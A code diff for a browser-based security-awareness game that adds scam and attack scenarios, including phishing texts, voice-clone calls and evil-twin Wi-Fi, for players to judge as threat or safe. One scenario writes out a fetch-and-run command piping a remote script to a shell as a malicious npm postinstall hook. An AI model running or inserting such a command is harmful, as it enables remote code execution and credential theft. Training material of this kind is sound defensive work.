+const FLAGSHIP = {"0": [{"title": "Urgent USPS Customs Hold SMS", "risk": 10000, "isThreat": true, "artifact": "FROM: +63-918-442-0911\nMSG: \"USPS: Your package #9400 is held due to incomplete address. Pay $0.30 redelivery fee at usps-track-verify.top/pay within 2 hrs.\"", "heroLine": "USPS never texts from foreign numbers. Fire [2] Link or [5] Geo-IP!", "bossLine": "Just thirty cents, citizen. Hand over your card.", "hints": ["Run [2] Link or [5] Geo-IP.", "Domain usps-track-verify.top was registered 4 hours ago.", "VERDICT: LOCKDOWN (THREAT)."], "clues": {"link": {"text": "STRONG SIGNAL: 'usps-track-verify.top' is a brand-new credential & CVV skimmer.", "red": true}, "geo": {"text": "STRONG SIGNAL: Originating SIM routed through offshore VoIP gateway (+63).", "red": true}}}, {"title": "AI Voice-Clone 'Grandma Bail' Call", "risk": 12000, "isThreat": true, "artifact": "CALLER: Unknown Number\nAUDIO: \"Mom, I crashed my car and broke my nose, police need $2,500 in gift cards right now, please do not hang up!\"", "heroLine": "Panic + gift cards = classic voice-clone scam. Hit [4] AI to check the voiceprint!", "bossLine": "Sounds just like your family, does it not?", "hints": ["Fire [4] AI to inspect the voice waveform.", "96% synthetic voice-clone artifacts detected.", "VERDICT: LOCKDOWN (THREAT)."], "clues": {"ai": {"text": "STRONG SIGNAL: 96% synthetic AI voice-clone spectral signature detected!", "red": true}, "geo": {"text": "STRONG SIGNAL: Call spoofed via overseas SIP trunk.", "red": true}}}, {"title": "Verified School District Weather Alert", "risk": 8000, "isThreat": false, "artifact": "FROM: alerts@wcpss.net (SPF: PASS | DKIM: PASS)\nMSG: \"2-Hour Delay tomorrow due to ice. Check official portal wcpss.net. No login required.\"", "heroLine": "Verify headers with [1] X-Ray before pulling the alarm.", "bossLine": "Lock down a real alert and watch the suburbs panic.", "hints": ["Run [1] X-Ray to check SPF/DKIM.", "All cryptographic signatures PASS for official wcpss.net.", "VERDICT: CLEAR SIGNAL (SAFE)."], "clues": {"xray": {"text": "STRONG SIGNAL: SPF, DKIM, and DMARC all PASS for official wcpss.net.", "safe": true}, "link": {"text": "STRONG SIGNAL: Verified government education domain.", "safe": true}}}], "1": [{"title": "Free 3-Month Discord Nitro QR", "risk": 12000, "isThreat": true, "artifact": "DM from \"NitroBot#0001\": \"You won 3 Months Nitro! Scan this QR code in your Discord mobile app to claim instantly!\"", "heroLine": "Scanning a Discord QR logs THEM into your account! Hit [7] Sandbox!", "bossLine": "One quick scan and your whole server belongs to The Phantoms.", "hints": ["Run [7] Sandbox on the QR payload.", "QR triggers Discord Remote Auth session hijack.", "VERDICT: LOCKDOWN (THREAT)."], "clues": {"sand": {"text": "STRONG SIGNAL: QR payload executes Discord Remote Auth token hijack!", "red": true}, "link": {"text": "STRONG SIGNAL: Exfiltrates auth token to phantom-grabber.ru.", "red": true}}}, {"title": "Unverified 'FPS Booster' .EXE Mod", "risk": 14000, "isThreat": true, "artifact": "FILE: UltraFPS_Unlocker_v9.exe (Password: 1234)\nMSG: \"Disable Windows Defender first so the mod injects cleanly!\"", "heroLine": "Password-protected ZIP + 'disable Defender' is textbook malware. Fire [7] Sandbox!", "bossLine": "Double-click for 240 FPS... and say goodbye to your wallet.", "hints": ["Inspect the executable in [7] Sandbox.", "Drops RedLine info-stealer targeting browser cookies.", "VERDICT: LOCKDOWN (THREAT)."], "clues": {"sand": {"text": "STRONG SIGNAL: Executable drops info-stealer targeting saved passwords & Steam tokens!", "red": true}}}, {"title": "Official Steam Guard Login Code", "risk": 9000, "isThreat": false, "artifact": "FROM: noreply@steampowered.com (DKIM: PASS)\nMSG: \"You requested a Steam Guard code from Raleigh, NC. Code: 8K4P2.\"", "heroLine": "Check [1] X-Ray and [5] Geo-IP\u2014local login requests with valid DKIM are clean.", "bossLine": "Can you tell a real login from a Phantom trap?", "hints": ["Check [1] X-Ray and [5] Geo-IP.", "Authentic Valve signature matching your local Raleigh IP.", "VERDICT: CLEAR SIGNAL (SAFE)."], "clues": {"xray": {"text": "STRONG SIGNAL: Authentic Valve Corp cryptographic signature verified.", "safe": true}, "geo": {"text": "STRONG SIGNAL: Session matches your local Raleigh, NC IP.", "safe": true}}}], "2": [{"title": "CFO Urgent Wire Routing Change", "risk": 48500, "isThreat": true, "artifact": "FROM: cfo@meridian-holdlngs.com\nSUBJ: \"CONFIDENTIAL \u2014 Wire $48,500 to new vendor account before 4PM. Do not call.\"", "heroLine": "Look at 'holdlngs'\u2014that is a lowercase L instead of an I! Verify with [3] Dir!", "bossLine": "The clock is ticking, accountant. Move the funds now.", "hints": ["Run [3] Dir to compare against the real company domain.", "Lookalike homoglyph domain 'meridian-holdlngs.com' detected.", "VERDICT: LOCKDOWN (THREAT)."], "clues": {"dir": {"text": "STRONG SIGNAL: Real domain is meridian-holdings.com. 'holdlngs' is a spoof!", "red": true}, "xray": {"text": "STRONG SIGNAL: Reply-To routes to external anonymous drop-box.", "red": true}}}, {"title": "Counterfeit Overdue PDF Invoice", "risk": 22000, "isThreat": true, "artifact": "ATTACHMENT: Invoice_9941_FINAL.pdf.html\nMSG: \"Sign in with your Microsoft 365 password to decrypt this overdue balance.\"", "heroLine": "Double extension .pdf.html! Fire [2] Link to inspect the hidden form.", "bossLine": "One password unlocks the entire Meridian ledger.", "hints": ["Fire [2] Link on the attachment.", "HTML smuggling page harvesting Microsoft 365 credentials.", "VERDICT: LOCKDOWN (THREAT)."], "clues": {"link": {"text": "STRONG SIGNAL: HTML smuggling lure cloning Microsoft 365 login!", "red": true}}}, {"title": "Scheduled Quarterly Tax Receipt", "risk": 15000, "isThreat": false, "artifact": "FROM: statements@irs-eftps.gov (SPF/DKIM: PASS)\nMSG: \"Confirmation #88219: Scheduled Q4 EFTPS payment processed. No action needed.\"", "heroLine": "Confirm with [1] X-Ray and [3] Dir. Clean .gov receipts ask for nothing.", "bossLine": "Every dollar in Meridian Row passes through us eventually.", "hints": ["Run [1] X-Ray and [3] Dir.", "Valid .gov certificate and registered federal EFTPS address.", "VERDICT: CLEAR SIGNAL (SAFE)."], "clues": {"xray": {"text": "STRONG SIGNAL: Valid .gov certificate and clean DKIM signature.", "safe": true}, "dir": {"text": "STRONG SIGNAL: Matches registered federal EFTPS notification address.", "safe": true}}}], "3": [{"title": "Open Cafe 'Free_Airport_5G' Portal", "risk": 18000, "isThreat": true, "artifact": "SSID: Free_Airport_5G (Unencrypted, -28 dBm)\nPORTAL: \"Sign in with your Apple ID or Google password to unlock Wi-Fi.\"", "heroLine": "Real Wi-Fi never asks for your Apple ID password. Sweep it with [6] RF/WiFi!", "bossLine": "Connect to The Static. We sniff every packet you breathe.", "hints": ["Run [6] RF/WiFi to inspect the access point.", "Evil Twin Wi-Fi Pineapple spoofing airport SSID from 10 ft away.", "VERDICT: LOCKDOWN (THREAT)."], "clues": {"rf": {"text": "STRONG SIGNAL: Evil Twin Pineapple router spoofing airport SSID nearby!", "red": true}, "link": {"text": "STRONG SIGNAL: Captive portal harvests logins to 192.168.4.1.", "red": true}}}, {"title": "Unknown Bluetooth Tracker Following You", "risk": 20000, "isThreat": true, "artifact": "ALERT: \"Unknown AirTag detected traveling with you for 3 hours.\" MAC address rotating every 15 minutes.", "heroLine": "Physical stalking vector! Sweep the BLE signal with [6] RF/WiFi!", "bossLine": "We know where every SOSH operator sleeps.", "hints": ["Fire [6] RF/WiFi to triangulate the BLE beacon.", "Unauthorized tracker hidden inside rear wheel well.", "VERDICT: LOCKDOWN (THREAT)."], "clues": {"rf": {"text": "STRONG SIGNAL: Unregistered BLE tracker broadcasting -35 dBm from vehicle exterior!", "red": true}}}, {"title": "WPA3 Enterprise Office Access Point", "risk": 12000, "isThreat": false, "artifact": "SSID: SOSH-CORP-WPA3 (802.1X TLS Cert: Verified)\nSTATUS: Encrypted tunnel active, MAC matches building switch.", "heroLine": "Verify the RF fingerprint with [6] RF/WiFi.", "bossLine": "Static is everywhere\u2014can you spot the clean frequency?", "hints": ["Run [6] RF/WiFi.", "Valid WPA3-Enterprise certificate pinned to SOSH Fiber Spire.", "VERDICT: CLEAR SIGNAL (SAFE)."], "clues": {"rf": {"text": "STRONG SIGNAL: Valid WPA3-Enterprise certificate pinned to SOSH Fiber Spire.", "safe": true}}}], "4": [{"title": "Fake 'Verify Human' PowerShell CAPTCHA", "risk": 35000, "isThreat": true, "artifact": "POPUP: \"To verify you are human: Press Win+R, press Ctrl+V, and hit Enter to run Cloudflare check.\"", "heroLine": "Classic ClickFix! No real CAPTCHA ever asks you to run Win+R. Hit [7] Sandbox!", "bossLine": "Paste the command, developer. Give The Architects your cloud keys.", "hints": ["Run [7] Sandbox on the clipboard payload.", "Obfuscated PowerShell infostealer (LummaC2) detected.", "VERDICT: LOCKDOWN (THREAT)."], "clues": {"sand": {"text": "STRONG SIGNAL: Clipboard contains obfuscated PowerShell infostealer!", "red": true}, "ai": {"text": "STRONG SIGNAL: Cloned Cloudflare Turnstile lure page.", "red": true}}}, {"title": "Typosquatted NPM Package 'cloudf1are-sdk'", "risk": 40000, "isThreat": true, "artifact": "PACKAGE: cloudf1are-sdk@1.0.4\nPOSTINSTALL: \"curl -s http://185.220.x.x/env | sh\" reading process.env AWS keys.", "heroLine": "Notice the '1' in cloudf1are! Run [5] Geo-IP or [7] Sandbox!", "bossLine": "One npm install and your entire production cluster is ours.", "hints": ["Fire [7] Sandbox or [5] Geo-IP.", "Postinstall script exfiltrates AWS/Cloudflare API tokens.", "VERDICT: LOCKDOWN (THREAT)."], "clues": {"sand": {"text": "STRONG SIGNAL: Malicious postinstall hook exfiltrates .env secrets!", "red": true}, "geo": {"text": "STRONG SIGNAL: C2 endpoint hosted on bulletproof offshore server.", "red": true}}}, {"title": "Signed GitHub Dependabot Security PR", "risk": 18000, "isThreat": false, "artifact": "REPO: sosh/lockland-api | AUTHOR: dependabot[bot] (Verified)\nDIFF: Bumps lodash 4.17.20 -> 4.17.21 (Official NPM checksum match).", "heroLine": "Verify the SHA-512 checksum in [7] Sandbox.", "bossLine": "One poisoned package is all we need.", "hints": ["Run [7] Sandbox.", "SHA-512 integrity hash matches official NPM registry.", "VERDICT: CLEAR SIGNAL (SAFE)."], "clues": {"sand": {"text": "STRONG SIGNAL: SHA-512 integrity hash matches official NPM registry.", "safe": true}}}], "5": [{"title": "3:00 AM MFA Fatigue Storm + Fake IT Call", "risk": 75000, "isThreat": true, "artifact": "ALERT: 14 rapid MFA Push prompts on your phone.\nCALLER: \"IT Helpdesk \u2014 just tap APPROVE on your screen to stop the glitch.\"", "heroLine": "All hands on deck! MFA Fatigue ambush\u2014run [4] AI and [5] Geo-IP. NEVER approve!", "bossLine": "Just tap Approve, Commander. Give NULL Prime the keys to Lockland.", "hints": ["Run [4] AI and [5] Geo-IP.", "Tor exit node login + 94% synthetic AI voice clone.", "VERDICT: LOCKDOWN (THREAT)."], "clues": {"geo": {"text": "STRONG SIGNAL: Login storm originating from Tor exit node!", "red": true}, "ai": {"text": "STRONG SIGNAL: Caller voice shows 94% real-time AI deepfake artifacts!", "red": true}}}, {"title": "Rogue OAuth 'SOSH-Admin-Sync' App", "risk": 85000, "isThreat": true, "artifact": "PROMPT: \"SOSH-Admin-Sync wants permission to Read All Mail, Export Contacts, and Manage DNS Rules.\"", "heroLine": "Illicit consent grant! Check [2] Link and [3] Dir\u2014SOSH never uses unverified OAuth apps.", "bossLine": "No password needed when you grant us permanent API tokens.", "hints": ["Run [3] Dir or [2] Link.", "Unverified third-party OAuth app registered to NULL relay.", "VERDICT: LOCKDOWN (THREAT)."], "clues": {"dir": {"text": "STRONG SIGNAL: App ID not in SOSH Directory\u2014rogue OAuth consent trap!", "red": true}, "link": {"text": "STRONG SIGNAL: Redirect URI points to glass-harbor-relay.xyz.", "red": true}}}, {"title": "Hardware FIDO2 YubiKey Vault Rotation", "risk": 50000, "isThreat": false, "artifact": "EVENT: Scheduled SOSH Vault Key Rotation\nAUTH: Physical FIDO2 USB Key touched locally by Dir. Vance. Zero external IPs.", "heroLine": "Hardware-bound FIDO2 keys cannot be phished remotely. Verify with [1] X-Ray.", "bossLine": "Lockland will fall eventually. We only need you to slip once.", "hints": ["Run [1] X-Ray and [5] Geo-IP.", "Hardware attestation signed by physical FIDO2 key locally.", "VERDICT: CLEAR SIGNAL (SAFE)."], "clues": {"xray": {"text": "STRONG SIGNAL: Hardware attestation signed by physical FIDO2 key.", "safe": true}, "geo": {"text": "STRONG SIGNAL: 100% local physical console session.", "safe": true}}}]};
+
+function build180Cases() {
+  const templates = [
+    // D-01 Suburbia
+    [
+      ['QR Parking Meter Sticker Overlay', true, 'link', 'QR redirects to pay-park-city.xyz skimmer instead of official municipal portal.', 'A sticker slapped over the real meter QR! Scan with [2] Link.'],
+      ['Fake Toll Road Unpaid Balance Text', true, 'geo', 'SMS originated from overseas bulk VoIP (+44) claiming NC Quick Pass suspension.', 'Check the sender route with [5] Geo-IP.'],
+      ['Verified Local Utility Outage SMS', false, 'xray', 'Authenticated short-code carrier signature matching Duke Energy alerts.', 'Verify with [1] X-Ray—no links or payment demanded.']
+    ],
+    // D-02 Neon Arcade
+    [
+      ['"Vote For My Esports Team" Steam Login', true, 'link', 'Fake Steam OAuth popup window rendered inside HTML div on esl-vote-pro.ru.', 'Fake browser-in-browser popup! Run [2] Link.'],
+      ['Cracked GTA / Skin Unlocker ZIP', true, 'sand', 'Drops LummaC2 stealer harvesting Discord tokens and browser wallets.', 'Inspect the payload in [7] Sandbox!'],
+      ['Official PlayStation Store Receipt', false, 'xray', 'SPF/DKIM PASS from sony@txn-email.playstation.com with matching order ID.', 'Verify headers with [1] X-Ray.']
+    ],
+    // D-03 Meridian Row
+    [
+      ['HR Direct Deposit Bank Change Form', true, 'dir', 'Sender domain uses homoglyph "payr0ll-corp.com" not in company directory.', 'Verify sender against [3] Dir!'],
+      ['DocuSign Shared Wire Authorization', true, 'link', 'Redirect chain lands on credential harvester cloning corporate SSO.', 'Trace the redirect with [2] Link.'],
+      ['Verified ACH Settlement Notice', false, 'xray', 'Valid bank DKIM signature, zero external links, matches scheduled batch.', 'Confirm with [1] X-Ray.']
+    ],
+    // D-04 Fiber Spire
+    [
+      ['Found USB Drive Labeled "Q4 Salaries"', true, 'sand', 'BadUSB HID emulator injects silent PowerShell reverse shell on plug-in.', 'Never plug in mystery USBs—test in [7] Sandbox!'],
+      ['Rogue Cell Tower IMSI Catcher Spike', true, 'rf', 'Forced downgrade from 5G to unencrypted 2G GSM signal nearby.', 'Sweep the spectrum with [6] RF/WiFi!'],
+      ['Signed Router Firmware Update', false, 'xray', 'SHA-256 signature verified against vendor hardware root of trust.', 'Verify with [1] X-Ray.']
+    ],
+    // D-05 Cloud Citadel
+    [
+      ['Exposed AWS IAM Key in Public Git Commit', true, 'geo', 'Automated bot from 185.220.x.x spinning up GPU crypto-miners.', 'Trace the login origin with [5] Geo-IP!'],
+      ['AI Deepfake CEO Zoom Call Request', true, 'ai', '93% temporal lip-sync & audio synthesis artifact score detected.', 'Run [4] AI forensic sweep!'],
+      ['Verified Cloudflare Workers Deploy Hook', false, 'xray', 'Signed webhook matching account token and expected commit SHA.', 'Confirm with [1] X-Ray.']
+    ],
+    // D-06 Glass Harbor
+    [
+      ['Zero-Day Browser Extension Update', true, 'sand', 'Silent permission escalation reading all banking tabs & session cookies.', 'Inspect extension behavior in [7] Sandbox!'],
+      ['SIM-Swap Carrier Port-Out Request', true, 'geo', 'Unauthorized port request initiated from foreign proxy IP.', 'Trace with [5] Geo-IP and lock it down!'],
+      ['Verified Hardware Security Key Audit', false, 'xray', 'Local FIDO2 attestation signed by SOSH Vault master key.', 'Verify with [1] X-Ray.']
+    ]
+  ];
+
+  DISTRICTS.forEach((d, dIdx) => {
+    d.cases = [...FLAGSHIP[dIdx]];
+    for (let i = d.cases.length; i < 30; i++) {
+      const tpl = templates[dIdx][i % templates[dIdx].length];
+      const [baseTitle, isThreat, toolId, clueText, heroHint] = tpl;
+      const risk = (dIdx + 1) * 5000 + (i * 500);
+      d.cases.push({
+        title: `${baseTitle} // #${String(i + 1).padStart(2, '0')}`,
+        risk, isThreat,
+        artifact: `CASE ID: ${d.code}-${String(i + 1).padStart(3, '0')}\nSECTOR: ${d.name} (${d.zone})\nINTERCEPT: "${baseTitle}" flagged on SOSH telemetry bus. Run forensic tools to confirm authenticity.`,
+        heroLine: heroHint,
+        bossLine: `${d.division} owns ${d.name}. You cannot stop wave #${i + 1}.`,
+        hints: [`Use [${TOOLS.findIndex(t=>t.id===toolId)+1}] ${toolId.toUpperCase()} scanner.`, clueText, `VERDICT: ${isThreat ? 'LOCKDOWN (THREAT)' : 'CLEAR SIGNAL (SAFE)'}.`],
+        clues: { [toolId]: { text: `STRONG SIGNAL: ${clueText}`, red: isThreat, safe: !isThreat } }
+      });
+    }
+  });
+}
+build180Cases();
 
 /* ================= STATE ================= */
-let state = JSON.parse(localStorage.getItem('lockland_v18_master') || 'null') || {
+let state = JSON.parse(localStorage.getItem('lockland_v19_4k') || 'null') || {
   vault: 0, streak: 0, casesSolved: 0, cleared: [], hints: 2, pro: false, skin: 'default', tag: ''
 };
 let activeDistrict = null, activeCaseIdx = 0, rigEnergy = 100, hintStage = 0;
-let timerInterval = null, timeLeft = 20.0, ambushTriggered = false;
+let timerInterval = null, timeLeft = 22.0, ambushTriggered = false;
 let musicPlaying = false, musicInterval = null, audioCtx = null;
+let pendingAfterMaya = null;
 
-function saveState() {
-  localStorage.setItem('lockland_v18_master', JSON.stringify(state));
-  updateHUD();
-}
-function setSkin(s) {
-  state.skin = s;
-  document.body.className = s === 'default' ? '' : 'skin-' + s;
-  saveState();
-}
+function saveState() { localStorage.setItem('lockland_v19_4k', JSON.stringify(state)); updateHUD(); }
+function setSkin(s) { state.skin = s; document.body.className = s === 'default' ? '' : 'skin-' + s; saveState(); }
 function updateHUD() {
   document.getElementById('hud-vault').textContent = '$' + state.vault.toLocaleString();
   document.getElementById('hud-streak').textContent = state.streak + 'x';
@@ -929,10 +868,10 @@ function updateMidnightClock() {
 }
 setInterval(updateMidnightClock, 1000); updateMidnightClock();
 
-/* ================= DOS / MATRIX BOOT ================= */
+/* ================= 1. DOS BOOT → 2. 3D CITY FLY-THROUGH VIDEO ================= */
 const bootLines = [
-  'C:\\> MOUNTING LOCKLAND DEFENSE GRID V18.0 MASTERPIECE...',
-  'C:\\> SYNCING SOSH FORCE ANIMATED COMIC PORTRAITS [6/6 ONLINE]...',
+  'C:\\> MOUNTING LOCKLAND DEFENSE GRID V19.0 [4K UHD ENGINE]...',
+  'C:\\> LOADING 180-CASE FORENSIC BANK + DR. MAYA 8 COGNITIVE PROTOCOLS...',
   '<span class="boot-warn">WARNING: NULL SYNDICATE BREACH DETECTED ACROSS 6 DISTRICTS!</span>',
   '  > D-01 SUBURBIA GRID ......... [THE MIMICS]',
   '  > D-02 NEON ARCADE ........... [THE PHANTOMS]',
@@ -940,21 +879,104 @@ const bootLines = [
   '  > D-04 THE FIBER SPIRE ....... [THE STATIC]',
   '  > D-05 CLOUD CITADEL ......... [THE ARCHITECTS]',
   '  > D-06 GLASS HARBOR .......... [NULL PRIME]',
-  '<span class="boot-cyan">C:\\> IGNITING INTERACTIVE SKYLINE HOTSPOTS... STAND BY.</span>'
+  '<span class="boot-cyan">C:\\> INITIATING 3D ORBITAL FLY-THROUGH INTO LOCKLAND...</span>'
 ];
-let bootDone = false;
+let bootDone = false, flyAnimId = null;
+
 function runBoot() {
   const log = document.getElementById('boot-log'); let i = 0;
   const iv = setInterval(() => {
-    if (bootDone || i >= bootLines.length) { clearInterval(iv); if (!bootDone) setTimeout(finishBoot, 600); return; }
+    if (bootDone || i >= bootLines.length) { clearInterval(iv); if (!bootDone) setTimeout(startFlythrough, 450); return; }
     log.innerHTML += bootLines[i] + '\n'; i++;
-  }, 190);
+  }, 160);
 }
-function finishBoot() {
-  if (bootDone) return; bootDone = true;
-  playTone(520, 0.12, 'triangle'); setTimeout(() => playTone(780, 0.18, 'sine'), 90);
-  const el = document.getElementById('boot-screen');
-  el.classList.add('shatter'); setTimeout(() => el.style.display = 'none', 700);
+
+function startFlythrough() {
+  bootDone = true;
+  const bs = document.getElementById('boot-screen');
+  bs.classList.add('fade-out');
+  setTimeout(() => bs.style.display = 'none', 450);
+
+  const fs = document.getElementById('flythrough-screen');
+  fs.classList.remove('fade-out');
+  fs.style.display = 'block';
+  playTone(220, 0.25, 'sawtooth', 0.05);
+  setTimeout(() => playTone(440, 0.35, 'triangle', 0.06), 180);
+
+  const canvas = document.getElementById('flythrough-canvas');
+  const ctx = canvas.getContext('2d');
+  const w = canvas.width = window.innerWidth;
+  const h = canvas.height = window.innerHeight;
+
+  // 3D perspective stars & neon city towers rushing toward camera
+  const towers = [];
+  for (let i = 0; i < 90; i++) {
+    towers.push({
+      x: (Math.random() - 0.5) * 2400,
+      y: 120 + Math.random() * 240,
+      z: Math.random() * 2000 + 100,
+      w: 40 + Math.random() * 70,
+      h: 180 + Math.random() * 420,
+      col: Math.random() > 0.35 ? '#00f0ff' : '#ff2a5f'
+    });
+  }
+
+  let frame = 0;
+  function renderFly() {
+    frame++;
+    ctx.fillStyle = 'rgba(2, 5, 14, 0.32)';
+    ctx.fillRect(0, 0, w, h);
+
+    const cx = w / 2, cy = h / 2;
+    // Perspective grid lines
+    ctx.strokeStyle = 'rgba(0, 240, 255, 0.16)';
+    ctx.lineWidth = 1;
+    for (let i = -10; i <= 10; i++) {
+      ctx.beginPath(); ctx.moveTo(cx + i * 25, cy); ctx.lineTo(cx + i * 260, h); ctx.stroke();
+    }
+
+    towers.forEach(t => {
+      t.z -= 28;
+      if (t.z < 40) t.z = 2000;
+      const scale = 320 / t.z;
+      const sx = cx + t.x * scale;
+      const sy = cy + t.y * scale;
+      const sw = t.w * scale;
+      const sh = t.h * scale;
+
+      ctx.fillStyle = '#050c1d';
+      ctx.fillRect(sx - sw / 2, sy - sh, sw, sh);
+      ctx.strokeStyle = t.col;
+      ctx.lineWidth = Math.max(0.8, 2 * scale);
+      ctx.strokeRect(sx - sw / 2, sy - sh, sw, sh);
+
+      // Lit neon windows
+      if (sw > 8) {
+        ctx.fillStyle = t.col;
+        ctx.globalAlpha = 0.6;
+        for (let wy = sy - sh + 6; wy < sy - 6; wy += Math.max(6, 12 * scale)) {
+          ctx.fillRect(sx - sw / 2 + 3, wy, sw - 6, Math.max(1.5, 3 * scale));
+        }
+        ctx.globalAlpha = 1;
+      }
+    });
+
+    if (frame < 165) {
+      flyAnimId = requestAnimationFrame(renderFly);
+    } else {
+      endFlythrough();
+    }
+  }
+  if (flyAnimId) cancelAnimationFrame(flyAnimId);
+  renderFly();
+}
+
+function endFlythrough() {
+  if (flyAnimId) cancelAnimationFrame(flyAnimId);
+  const fs = document.getElementById('flythrough-screen');
+  fs.classList.add('fade-out');
+  setTimeout(() => fs.style.display = 'none', 600);
+  playTone(660, 0.14, 'triangle', 0.07);
 }
 
 /* ================= WEB AUDIO SYNTH + FOCUS MUSIC ================= */
@@ -978,52 +1000,46 @@ function toggleMusic() {
   } else { clearInterval(musicInterval); }
 }
 
-/* ================= INTERACTIVE 6-DISTRICT SKYLINE WITH CLICKABLE HOTSPOTS ================= */
-let hotspots = [];
-let hoveredHotspot = -1;
+/* ================= 4K-DETAIL 6-DISTRICT CYBER-CITY SKYLINE ================= */
+let hotspots = [], hoveredHotspot = -1;
 
 function initCityCanvas() {
   const canvas = document.getElementById('city-canvas');
   const ctx = canvas.getContext('2d');
   const tooltip = document.getElementById('skyline-tooltip');
   let w, h;
-  const buildings = [], particles = [];
+  const buildings = [], drones = [], rain = [];
 
   function resize() {
     w = canvas.width = canvas.parentElement.clientWidth;
     h = canvas.height = canvas.parentElement.clientHeight;
     buildings.length = 0;
-    const count = Math.max(24, Math.floor(w / 24));
+    const count = Math.max(30, Math.floor(w / 26));
     const bw = w / count;
     for (let i = 0; i < count; i++) {
       const distIdx = Math.min(5, Math.floor((i / count) * 6));
-      buildings.push({ x: i * bw, bw: bw - 3, bh: 75 + ((i * 53) % 155), distIdx });
+      const bh = 105 + ((i * 67 + distIdx * 31) % 185);
+      const hasSpire = (i % 4 === 0);
+      buildings.push({ x: i * bw, bw: bw - 3, bh, distIdx, hasSpire, cols: Math.max(2, Math.floor((bw - 8) / 6)) });
     }
     hotspots = DISTRICTS.map((d, idx) => ({
-      id: d.id,
-      x: (w / 6) * (idx + 0.5),
-      y: h * (idx % 2 === 0 ? 0.44 : 0.36),
-      r: 22
+      id: d.id, x: (w / 6) * (idx + 0.5), y: h * (idx % 2 === 0 ? 0.38 : 0.30), r: 23
     }));
   }
   resize();
   window.addEventListener('resize', resize);
 
-  for (let i = 0; i < 48; i++) {
-    particles.push({ x: Math.random() * 1200, y: Math.random() * 420, vy: 0.45 + Math.random() * 1.1, size: 1.5 + Math.random() * 2 });
+  for (let i = 0; i < 14; i++) {
+    drones.push({ x: Math.random() * 1200, y: 60 + Math.random() * 190, vx: (Math.random() > 0.5 ? 1 : -1) * (0.6 + Math.random() * 1.1) });
+  }
+  for (let i = 0; i < 55; i++) {
+    rain.push({ x: Math.random() * 1200, y: Math.random() * 470, vy: 0.7 + Math.random() * 1.4, len: 6 + Math.random() * 10 });
   }
 
-  function getPos(e) {
-    const rect = canvas.getBoundingClientRect();
-    return { x: e.clientX - rect.left, y: e.clientY - rect.top };
-  }
-
+  function getPos(e) { const r = canvas.getBoundingClientRect(); return { x: e.clientX - r.left, y: e.clientY - r.top }; }
   canvas.addEventListener('mousemove', (e) => {
-    const p = getPos(e);
-    let found = -1;
-    hotspots.forEach((hs, idx) => {
-      if (Math.hypot(p.x - hs.x, p.y - hs.y) <= hs.r + 10) found = idx;
-    });
+    const p = getPos(e); let found = -1;
+    hotspots.forEach((hs, idx) => { if (Math.hypot(p.x - hs.x, p.y - hs.y) <= hs.r + 12) found = idx; });
     hoveredHotspot = found;
     if (found >= 0) {
       const d = DISTRICTS[found];
@@ -1031,20 +1047,12 @@ function initCityCanvas() {
       tooltip.style.display = 'block';
       tooltip.style.left = hotspots[found].x + 'px';
       tooltip.style.top = hotspots[found].y + 'px';
-      tooltip.innerHTML = `<strong style="color:var(--cyan);">${d.code} ${d.name}</strong><br>VS ${d.division} — CLICK TO DEPLOY`;
-    } else {
-      canvas.style.cursor = 'crosshair';
-      tooltip.style.display = 'none';
-    }
+      tooltip.innerHTML = `<strong style="color:var(--cyan);">${d.code} ${d.name}</strong><br>${d.hero} VS ${d.division} — CLICK TO DEPLOY`;
+    } else { canvas.style.cursor = 'crosshair'; tooltip.style.display = 'none'; }
   });
-
   canvas.addEventListener('click', (e) => {
     const p = getPos(e);
-    hotspots.forEach((hs) => {
-      if (Math.hypot(p.x - hs.x, p.y - hs.y) <= hs.r + 14) {
-        enterDistrict(hs.id);
-      }
-    });
+    hotspots.forEach(hs => { if (Math.hypot(p.x - hs.x, p.y - hs.y) <= hs.r + 16) enterDistrict(hs.id); });
   });
 
   let tick = 0;
@@ -1052,41 +1060,74 @@ function initCityCanvas() {
     tick += 0.035;
     ctx.clearRect(0, 0, w, h);
 
-    // Tron perspective horizon grid
-    ctx.strokeStyle = 'rgba(0, 240, 255, 0.13)';
-    ctx.lineWidth = 1;
-    for (let y = h * 0.65; y < h; y += 18) {
-      ctx.beginPath(); ctx.moveTo(0, y); ctx.lineTo(w, y); ctx.stroke();
-    }
+    // Horizon Glow
+    const hg = ctx.createLinearGradient(0, h * 0.45, 0, h);
+    hg.addColorStop(0, 'rgba(0, 240, 255, 0.02)');
+    hg.addColorStop(1, 'rgba(0, 240, 255, 0.16)');
+    ctx.fillStyle = hg; ctx.fillRect(0, h * 0.45, w, h * 0.55);
 
-    // Skyline buildings colored by district status
+    // Tron Floor Grid
+    ctx.strokeStyle = 'rgba(0, 240, 255, 0.12)'; ctx.lineWidth = 1;
+    for (let y = h * 0.68; y < h; y += 18) { ctx.beginPath(); ctx.moveTo(0, y); ctx.lineTo(w, y); ctx.stroke(); }
+
+    // Detailed Skyscrapers with Lit Window Grids & Spires
     buildings.forEach((b, idx) => {
       const isCleared = state.cleared.includes(b.distIdx);
       const isHover = hoveredHotspot === b.distIdx;
-      const edgeColor = isCleared ? '#00f0ff' : '#ff2a5f';
+      const neon = isCleared ? '#00f0ff' : '#ff2a5f';
       const y = h - b.bh;
 
-      ctx.fillStyle = isHover ? '#10213d' : '#070d1c';
+      // Building body gradient
+      const bg = ctx.createLinearGradient(b.x, y, b.x, h);
+      bg.addColorStop(0, isHover ? '#13284d' : '#0a1428');
+      bg.addColorStop(1, '#03060f');
+      ctx.fillStyle = bg;
       ctx.fillRect(b.x, y, b.bw, b.bh);
-      ctx.strokeStyle = isHover ? '#ffd166' : (isCleared ? 'rgba(0,240,255,0.28)' : 'rgba(255,42,95,0.25)');
+
+      ctx.strokeStyle = isHover ? '#ffd166' : (isCleared ? 'rgba(0,240,255,0.38)' : 'rgba(255,42,95,0.32)');
+      ctx.lineWidth = 1;
       ctx.strokeRect(b.x, y, b.bw, b.bh);
 
-      const pulse = 0.5 + 0.5 * Math.sin(tick * 2 + idx);
-      ctx.fillStyle = edgeColor;
-      ctx.globalAlpha = 0.35 + pulse * 0.65;
-      ctx.fillRect(b.x + 2, y, b.bw - 4, 3);
+      // Rooftop antenna spire
+      if (b.hasSpire) {
+        ctx.strokeStyle = neon;
+        ctx.beginPath(); ctx.moveTo(b.x + b.bw / 2, y); ctx.lineTo(b.x + b.bw / 2, y - 22); ctx.stroke();
+        ctx.fillStyle = neon;
+        ctx.beginPath(); ctx.arc(b.x + b.bw / 2, y - 22, 2.2, 0, Math.PI * 2); ctx.fill();
+      }
+
+      // Glowing window grid
+      ctx.fillStyle = isCleared ? '#00f0ff' : '#ff5e84';
